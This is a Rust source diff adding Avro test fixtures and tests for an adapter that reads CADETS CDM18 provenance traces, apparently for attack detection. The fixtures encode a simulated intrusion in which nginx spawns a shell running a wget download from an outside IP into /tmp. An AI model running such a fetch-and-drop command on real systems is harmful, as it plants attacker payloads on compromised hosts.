@@ -216,6 +216,341 @@ pub fn write_all(dir: &std::path::Path) -> std::io::Result<()> {
     Ok(())
 }
 
+use apache_avro::types::Value;
+
+/// The permissive map-of-map schema every CDM fixture file is written with.
+pub fn cdm_schema() -> apache_avro::Schema {
+    apache_avro::Schema::parse_str(
+        r#"{"type":"map","values":{"type":"map","values":["null","string","long",
+           {"type":"fixed","name":"UUID","size":16}]}}"#,
+    )
+    .expect("fixture schema")
+}
+
+/// Inner-map values are a union in the schema, and apache-avro validates on
+/// write, so each must be wrapped with its branch index. The outer map is not.
+pub fn wrap(v: Value) -> Value {
+    match v {
+        Value::Null => Value::Union(0, Box::new(Value::Null)),
+        Value::String(_) => Value::Union(1, Box::new(v)),
+        Value::Long(_) => Value::Union(2, Box::new(v)),
+        Value::Fixed(..) => Value::Union(3, Box::new(v)),
+        other => other,
+    }
+}
+
+/// The datum union as a single-entry map keyed by the fully qualified branch
+/// name. A map rather than a record because the fixture schema is a
+/// map-of-map.
+pub fn datum(type_name: &str, fields: Vec<(&str, Value)>) -> Value {
+    let inner: std::collections::HashMap<String, Value> = fields
+        .into_iter()
+        .map(|(k, v)| (k.to_string(), wrap(v)))
+        .collect();
+    Value::Map(std::collections::HashMap::from([(
+        format!("{}.{}", aetia_cadets::CDM18_NAMESPACE, type_name),
+        Value::Map(inner),
+    )]))
+}
+
+/// A 16-byte CDM UUID whose last byte is `n`.
+pub fn cdm_uuid(n: u8) -> Value {
+    let mut b = vec![0u8; 16];
+    b[15] = n;
+    Value::Fixed(16, b)
+}
+
+fn process_record(n: u8, pid: i64, start: i64) -> Value {
+    datum(
+        "Subject",
+        vec![
+            ("uuid", cdm_uuid(n)),
+            ("type", Value::String("SUBJECT_PROCESS".into())),
+            ("cid", Value::Long(pid)),
+            ("startTimestampNanos", Value::Long(start)),
+        ],
+    )
+}
+
+fn event_record(n: u8, ty: &str, subject: u8, object: u8, ts: i64, path: Option<&str>) -> Value {
+    let mut f = vec![
+        ("uuid", cdm_uuid(n)),
+        ("type", Value::String(ty.into())),
+        ("subject", cdm_uuid(subject)),
+        ("predicateObject", cdm_uuid(object)),
+        ("timestampNanos", Value::Long(ts)),
+    ];
+    if let Some(p) = path {
+        f.push(("predicateObjectPath", Value::String(p.into())));
+    }
+    datum("Event", f)
+}
+
+fn write_trace(
+    dir: &std::path::Path,
+    name: &str,
+    records: &[Value],
+) -> std::io::Result<std::path::PathBuf> {
+    std::fs::create_dir_all(dir)?;
+    let path = dir.join(name);
+    aetia_cadets::write_ocf(&path, records, &cdm_schema())
+        .map_err(|e| std::io::Error::other(e.to_string()))?;
+    Ok(path)
+}
+
+/// The spec's worked example as CDM18 records, the same five-node chain as
+/// `wget_drop`: an inbound connection reaches nginx, which forks a shell,
+/// which forks wget, which writes the dropped file. Five entity records
+/// (ordinals 0-4) then four events (ordinals 5-8).
+pub fn wget_drop_trace(dir: &std::path::Path) -> std::io::Result<std::path::PathBuf> {
+    let records = vec![
+        datum(
+            "NetFlowObject",
+            vec![
+                ("uuid", cdm_uuid(1)),
+                ("localAddress", Value::String("10.0.0.5".into())),
+                ("localPort", Value::Long(44321)),
+                ("remoteAddress", Value::String("81.49.200.166".into())),
+                ("remotePort", Value::Long(80)),
+            ],
+        ),
+        process_record(2, 4721, 100),
+        process_record(3, 4988, 150),
+        process_record(4, 4991, 200),
+        datum("FileObject", vec![("uuid", cdm_uuid(5))]),
+        event_record(90, "EVENT_RECVFROM", 2, 1, 1000, None),
+        event_record(91, "EVENT_FORK", 2, 3, 2000, None),
+        event_record(92, "EVENT_FORK", 3, 4, 3000, None),
+        event_record(93, "EVENT_WRITE", 4, 5, 4000, Some("/tmp/vUgefal")),
+    ];
+    write_trace(dir, "wget-drop-cdm.bin", &records)
+}
+
+/// A known mix of what a build cannot use, plus one mappable event, so drop
+/// accounting is exercised in both categories and in the fatal set.
+/// Ten records:
+/// - 2 entities (a process, a file) and 1 mapped event (EVENT_WRITE);
+/// - GAP, no mapping here: a `MemoryObject`, a `SUBJECT_THREAD` subject, and
+///   an `EVENT_OPEN`;
+/// - DAMAGE: a `FileObject` with no uuid, a `Subject` with no type, an
+///   `EVENT_READ` naming an object that was never defined, and an empty map
+///   that is not a datum at all (counted malformed, which `--strict` fails on).
+pub fn malformed_trace(dir: &std::path::Path) -> std::io::Result<std::path::PathBuf> {
+    let records = vec![
+        process_record(1, 4991, 100),
+        datum("FileObject", vec![("uuid", cdm_uuid(2))]),
+        datum("MemoryObject", vec![("uuid", cdm_uuid(3))]),
+        datum(
+            "Subject",
+            vec![
+                ("uuid", cdm_uuid(4)),
+                ("type", Value::String("SUBJECT_THREAD".into())),
+            ],
+        ),
+        datum("FileObject", vec![]),
+        datum("Subject", vec![("uuid", cdm_uuid(5))]),
+        Value::Map(Default::default()),
+        event_record(90, "EVENT_WRITE", 1, 2, 1000, Some("/tmp/vUgefal")),
+        event_record(91, "EVENT_OPEN", 1, 2, 1100, None),
+        event_record(92, "EVENT_READ", 1, 77, 1200, None),
+    ];
+    write_trace(dir, "malformed-cdm.bin", &records)
+}
+
+/// The real `TCCDMDatum` envelope, as `docs/TCCDMDatum.avsc` defines it: a
+/// record named `TCCDMDatum` in the CDM18 namespace, whose `datum` field is a
+/// sixteen-branch union, beside `CDMVersion` and `source`. Every other fixture
+/// here encodes the inner datum alone, which is not what a real file contains.
+///
+/// The branch records are reduced to the fields this adapter reads, but the
+/// sixteen names and their order are exactly `aetia_cadets::DATUM_BRANCHES`,
+/// pinned by `the_envelope_schema_matches_the_adapters_branch_order`: a decoded
+/// union carries only its index, so a reordered branch list would mis-identify
+/// every record type while still parsing. The E3 schema itself is third-party
+/// material the repository deliberately does not vendor, so this is written out
+/// rather than loaded from `docs/`.
+const ENVELOPE_SCHEMA_JSON: &str = r#"{
+  "type": "record", "name": "TCCDMDatum", "namespace": "com.bbn.tc.schema.avro.cdm18",
+  "fields": [
+    {"name": "datum", "type": [
+      {"type": "record", "name": "Host", "fields": []},
+      {"type": "record", "name": "Principal", "fields": [
+        {"name": "uuid", "type": {"type": "fixed", "name": "UUID", "size": 16}},
+        {"name": "userId", "type": "string"},
+        {"name": "username", "type": ["null", "string"]}]},
+      {"type": "record", "name": "ProvenanceTagNode", "fields": []},
+      {"type": "record", "name": "Subject", "fields": [
+        {"name": "uuid", "type": "UUID"},
+        {"name": "type", "type": {"type": "enum", "name": "SubjectType",
+          "symbols": ["SUBJECT_PROCESS", "SUBJECT_THREAD", "SUBJECT_UNIT", "SUBJECT_BASIC_BLOCK"]}},
+        {"name": "cid", "type": "int"},
+        {"name": "startTimestampNanos", "type": "long"},
+        {"name": "cmdLine", "type": ["null", "string"]}]},
+      {"type": "record", "name": "FileObject", "fields": [{"name": "uuid", "type": "UUID"}]},
+      {"type": "record", "name": "UnnamedPipeObject", "fields": [{"name": "uuid", "type": "UUID"}]},
+      {"type": "record", "name": "RegistryKeyObject", "fields": []},
+      {"type": "record", "name": "PacketSocketObject", "fields": []},
+      {"type": "record", "name": "NetFlowObject", "fields": [
+        {"name": "uuid", "type": "UUID"},
+        {"name": "localAddress", "type": "string"},
+        {"name": "localPort", "type": "int"},
+        {"name": "remoteAddress", "type": "string"},
+        {"name": "remotePort", "type": "int"}]},
+      {"type": "record", "name": "MemoryObject", "fields": []},
+      {"type": "record", "name": "SrcSinkObject", "fields": []},
+      {"type": "record", "name": "Event", "fields": [
+        {"name": "uuid", "type": "UUID"},
+        {"name": "type", "type": {"type": "enum", "name": "EventType",
+          "symbols": ["EVENT_FORK", "EVENT_OPEN", "EVENT_READ", "EVENT_RECVFROM", "EVENT_WRITE"]}},
+        {"name": "subject", "type": ["null", "UUID"]},
+        {"name": "predicateObject", "type": ["null", "UUID"]},
+        {"name": "predicateObjectPath", "type": ["null", "string"]},
+        {"name": "timestampNanos", "type": "long"}]},
+      {"type": "record", "name": "UnitDependency", "fields": []},
+      {"type": "record", "name": "TimeMarker", "fields": []},
+      {"type": "record", "name": "StartMarker", "fields": []},
+      {"type": "record", "name": "EndMarker", "fields": []}
+    ]},
+    {"name": "CDMVersion", "type": "string"},
+    {"name": "source", "type": {"type": "enum", "name": "InstrumentationSource",
+      "symbols": ["SOURCE_ANDROID_JAVA_CLEARSCOPE", "SOURCE_ANDROID_NATIVE_CLEARSCOPE",
+                  "SOURCE_FREEBSD_OPENBSM_TRACE", "SOURCE_FREEBSD_DTRACE_CADETS"]}}
+  ]
+}"#;
+
+fn envelope_schema() -> apache_avro::Schema {
+    apache_avro::Schema::parse_str(ENVELOPE_SCHEMA_JSON).expect("envelope schema")
+}
+
+/// An enum value carrying the index its schema gives the symbol. A symbol that
+/// is not in the list is a fixture bug, not a test case.
+fn sym(symbols: &[&str], name: &str) -> Value {
+    let i = symbols.iter().position(|s| *s == name).expect("symbol");
+    Value::Enum(i as u32, name.to_string())
+}
+
+const EVENT_TYPES: [&str; 5] = [
+    "EVENT_FORK",
+    "EVENT_OPEN",
+    "EVENT_READ",
+    "EVENT_RECVFROM",
+    "EVENT_WRITE",
+];
+
+/// One `TCCDMDatum`. Fields are given in schema order, and `datum` carries the
+/// branch's index in `DATUM_BRANCHES`, which is how a reader names it.
+fn envelope(type_name: &str, fields: Vec<(&str, Value)>) -> Value {
+    let index = aetia_cadets::DATUM_BRANCHES
+        .iter()
+        .position(|b| *b == type_name)
+        .expect("a CDM18 datum branch");
+    let branch = Value::Record(
+        fields
+            .into_iter()
+            .map(|(k, v)| (k.to_string(), v))
+            .collect(),
+    );
+    Value::Record(vec![
+        (
+            "datum".to_string(),
+            Value::Union(index as u32, Box::new(branch)),
+        ),
+        ("CDMVersion".to_string(), Value::String("18".to_string())),
+        (
+            "source".to_string(),
+            sym(
+                &[
+                    "SOURCE_ANDROID_JAVA_CLEARSCOPE",
+                    "SOURCE_ANDROID_NATIVE_CLEARSCOPE",
+                    "SOURCE_FREEBSD_OPENBSM_TRACE",
+                    "SOURCE_FREEBSD_DTRACE_CADETS",
+                ],
+                "SOURCE_FREEBSD_DTRACE_CADETS",
+            ),
+        ),
+    ])
+}
+
+fn opt(v: Option<Value>) -> Value {
+    match v {
+        Some(v) => Value::Union(1, Box::new(v)),
+        None => Value::Union(0, Box::new(Value::Null)),
+    }
+}
+
+fn envelope_process(n: u8, pid: i32, start: i64, cmdline: &str) -> Value {
+    envelope(
+        "Subject",
+        vec![
+            ("uuid", cdm_uuid(n)),
+            (
+                "type",
+                sym(
+                    &[
+                        "SUBJECT_PROCESS",
+                        "SUBJECT_THREAD",
+                        "SUBJECT_UNIT",
+                        "SUBJECT_BASIC_BLOCK",
+                    ],
+                    "SUBJECT_PROCESS",
+                ),
+            ),
+            ("cid", Value::Int(pid)),
+            ("startTimestampNanos", Value::Long(start)),
+            ("cmdLine", opt(Some(Value::String(cmdline.to_string())))),
+        ],
+    )
+}
+
+fn envelope_event(n: u8, ty: &str, subject: u8, object: u8, ts: i64, path: Option<&str>) -> Value {
+    envelope(
+        "Event",
+        vec![
+            ("uuid", cdm_uuid(n)),
+            ("type", sym(&EVENT_TYPES, ty)),
+            ("subject", opt(Some(cdm_uuid(subject)))),
+            ("predicateObject", opt(Some(cdm_uuid(object)))),
+            (
+                "predicateObjectPath",
+                opt(path.map(|p| Value::String(p.to_string()))),
+            ),
+            ("timestampNanos", Value::Long(ts)),
+        ],
+    )
+}
+
+/// The worked example again — the same five-node chain as `wget_drop_trace` —
+/// but encoded through the real `TCCDMDatum` envelope instead of a bare datum.
+/// This is the only fixture whose bytes have the shape a CADETS E3 file has,
+/// so it is what keeps the adapter able to read one.
+pub fn envelope_trace(dir: &std::path::Path) -> std::io::Result<std::path::PathBuf> {
+    let records = vec![
+        envelope(
+            "NetFlowObject",
+            vec![
+                ("uuid", cdm_uuid(1)),
+                ("localAddress", Value::String("10.0.0.5".into())),
+                ("localPort", Value::Int(44321)),
+                ("remoteAddress", Value::String("81.49.200.166".into())),
+                ("remotePort", Value::Int(80)),
+            ],
+        ),
+        envelope_process(2, 4721, 100, "nginx: worker process"),
+        envelope_process(3, 4988, 150, "/bin/sh -c wget http://81.49.200.166/vUgefal"),
+        envelope_process(4, 4991, 200, "wget http://81.49.200.166/vUgefal"),
+        envelope("FileObject", vec![("uuid", cdm_uuid(5))]),
+        envelope_event(90, "EVENT_RECVFROM", 2, 1, 1000, None),
+        envelope_event(91, "EVENT_FORK", 2, 3, 2000, None),
+        envelope_event(92, "EVENT_FORK", 3, 4, 3000, None),
+        envelope_event(93, "EVENT_WRITE", 4, 5, 4000, Some("/tmp/vUgefal")),
+    ];
+    std::fs::create_dir_all(dir)?;
+    let path = dir.join("wget-drop-envelope.bin");
+    aetia_cadets::write_ocf(&path, &records, &envelope_schema())
+        .map_err(|e| std::io::Error::other(e.to_string()))?;
+    Ok(path)
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -330,5 +665,181 @@ mod tests {
         ];
         want.sort_unstable();
         assert_eq!(kinds, want);
+    }
+
+    /// `variant` names a datum branch by its index, so the fixture schema's
+    /// union must list the sixteen branches in the adapter's order exactly. A
+    /// transposition here would parse and then mis-identify every record.
+    #[test]
+    fn the_envelope_schema_matches_the_adapters_branch_order() {
+        let schema = envelope_schema();
+        let apache_avro::Schema::Record(record) = &schema else {
+            panic!("the envelope is a record: {schema:?}");
+        };
+        assert_eq!(record.name.name, "TCCDMDatum");
+        assert_eq!(
+            record.name.namespace.as_deref(),
+            Some(aetia_cadets::CDM18_NAMESPACE)
+        );
+        let datum = record
+            .fields
+            .iter()
+            .find(|f| f.name == "datum")
+            .expect("a datum field");
+        let apache_avro::Schema::Union(union) = &datum.schema else {
+            panic!("datum is a union: {:?}", datum.schema);
+        };
+        let names: Vec<&str> = union
+            .variants()
+            .iter()
+            .map(|v| match v {
+                apache_avro::Schema::Record(r) => r.name.name.as_str(),
+                other => panic!("every branch is a record: {other:?}"),
+            })
+            .collect();
+        assert_eq!(names, aetia_cadets::DATUM_BRANCHES);
+    }
+
+    /// The reduced envelope above is written from `docs/TCCDMDatum.avsc`, which
+    /// is third-party material the repository fetches rather than vendors. When
+    /// that file is present this checks the reduction against it, so a branch
+    /// order or a field shape that drifts from BBN's own schema fails here
+    /// instead of surviving to the manual E3 run. Without the file there is
+    /// nothing to compare, and the test says so rather than passing silently.
+    #[test]
+    fn the_reduced_envelope_agrees_with_the_real_schema_when_it_is_present() {
+        let real_path = std::path::Path::new("../../docs/TCCDMDatum.avsc");
+        let Ok(text) = std::fs::read_to_string(real_path) else {
+            eprintln!(
+                "skipped: {} is absent; fetch it to check the reduction against BBN's schema",
+                real_path.display()
+            );
+            return;
+        };
+        let real = apache_avro::Schema::parse_str(&text).expect("the real schema parses");
+        let (real_branches, ours) = (datum_branches(&real), datum_branches(&envelope_schema()));
+
+        let real_names: Vec<&str> = real_branches.iter().map(name_of).collect();
+        assert_eq!(
+            real_names,
+            aetia_cadets::DATUM_BRANCHES,
+            "the adapter's branch order no longer matches BBN's"
+        );
+
+        // Every field the reduction declares must exist in the real branch with
+        // the same nullability. A field we treat as always present that is in
+        // fact optional reads a null as damage; the reverse drops a value.
+        for (theirs, mine) in real_branches.iter().zip(ours.iter()) {
+            for f in fields_of(mine) {
+                let real_field = fields_of(theirs)
+                    .into_iter()
+                    .find(|r| r.name == f.name)
+                    .unwrap_or_else(|| {
+                        panic!("{}.{} is not in the real schema", name_of(mine), f.name)
+                    });
+                assert_eq!(
+                    nullable(&f.schema),
+                    nullable(&real_field.schema),
+                    "{}.{} differs in nullability from the real schema",
+                    name_of(mine),
+                    f.name
+                );
+            }
+        }
+    }
+
+    fn datum_branches(schema: &apache_avro::Schema) -> Vec<apache_avro::Schema> {
+        let apache_avro::Schema::Record(record) = schema else {
+            panic!("the envelope is a record");
+        };
+        let datum = record
+            .fields
+            .iter()
+            .find(|f| f.name == "datum")
+            .expect("a datum field");
+        let apache_avro::Schema::Union(union) = &datum.schema else {
+            panic!("datum is a union");
+        };
+        union.variants().to_vec()
+    }
+
+    fn name_of(schema: &apache_avro::Schema) -> &str {
+        match schema {
+            apache_avro::Schema::Record(r) => r.name.name.as_str(),
+            other => panic!("every branch is a record: {other:?}"),
+        }
+    }
+
+    fn fields_of(schema: &apache_avro::Schema) -> Vec<apache_avro::schema::RecordField> {
+        match schema {
+            apache_avro::Schema::Record(r) => r.fields.clone(),
+            other => panic!("every branch is a record: {other:?}"),
+        }
+    }
+
+    fn nullable(schema: &apache_avro::Schema) -> bool {
+        matches!(schema, apache_avro::Schema::Union(u)
+            if u.variants().iter().any(|v| matches!(v, apache_avro::Schema::Null)))
+    }
+
+    /// The defect this fixture exists for: a real record is a three-field
+    /// `TCCDMDatum`, and an adapter that only understands a bare datum reads
+    /// nothing at all from one.
+    #[test]
+    fn the_envelope_trace_decodes_to_real_three_field_envelopes() {
+        let dir = std::env::temp_dir().join("aetia-fixtures-envelope");
+        let _ = std::fs::remove_dir_all(&dir);
+        let path = envelope_trace(&dir).expect("envelope trace");
+        let records: Vec<Value> = aetia_cadets::RecordStream::open(&path, None)
+            .expect("open")
+            .map(|r| r.expect("record").1)
+            .collect();
+        assert_eq!(records.len(), 9);
+
+        match &records[0] {
+            Value::Record(fields) => {
+                let keys: Vec<&str> = fields.iter().map(|(k, _)| k.as_str()).collect();
+                assert_eq!(keys, vec!["datum", "CDMVersion", "source"]);
+            }
+            other => panic!("a record decodes to a record: {other:?}"),
+        }
+
+        let names: Vec<&str> = records
+            .iter()
+            .map(|r| {
+                aetia_cadets::variant(r)
+                    .unwrap_or_else(|| panic!("the envelope must resolve: {r:?}"))
+                    .0
+            })
+            .collect();
+        assert_eq!(
+            names,
+            vec![
+                "NetFlowObject",
+                "Subject",
+                "Subject",
+                "Subject",
+                "FileObject",
+                "Event",
+                "Event",
+                "Event",
+                "Event"
+            ]
+        );
+    }
+
+    #[test]
+    fn the_cdm_traces_are_readable_avro() {
+        let dir = std::env::temp_dir().join("aetia-fixtures-cdm");
+        let _ = std::fs::remove_dir_all(&dir);
+        for (path, records) in [
+            (wget_drop_trace(&dir).expect("wget-drop"), 9),
+            (malformed_trace(&dir).expect("malformed"), 10),
+        ] {
+            let n = aetia_cadets::RecordStream::open(&path, None)
+                .expect("open")
+                .count();
+            assert_eq!(n, records, "{}", path.display());
+        }
     }
 }
